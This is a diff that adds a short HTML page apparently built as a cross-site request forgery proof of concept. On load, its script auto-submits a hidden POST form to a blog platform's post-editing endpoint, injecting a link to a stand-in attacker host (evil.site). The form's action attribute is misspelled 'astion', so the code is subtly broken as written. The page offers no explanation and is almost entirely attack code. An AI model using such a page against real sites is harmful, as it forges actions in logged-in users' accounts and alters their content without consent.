@@ -1,0 +1,14 @@
+<!DOCTYPE html>
+<html>
+    <head>
+        <meta charset="UTF-8">
+    </head>
+    <body>
+        <form id="myForm" astion="http://i.cnblogs.com/posts/edit" method="POST">
+            <input name="content" value="<a href='http://evil.site/csrf.html'>click me</a>">
+        </form>
+        <script>
+            document.getElementById('myForm').submit();
+        </script>
+    </body>
+</html>
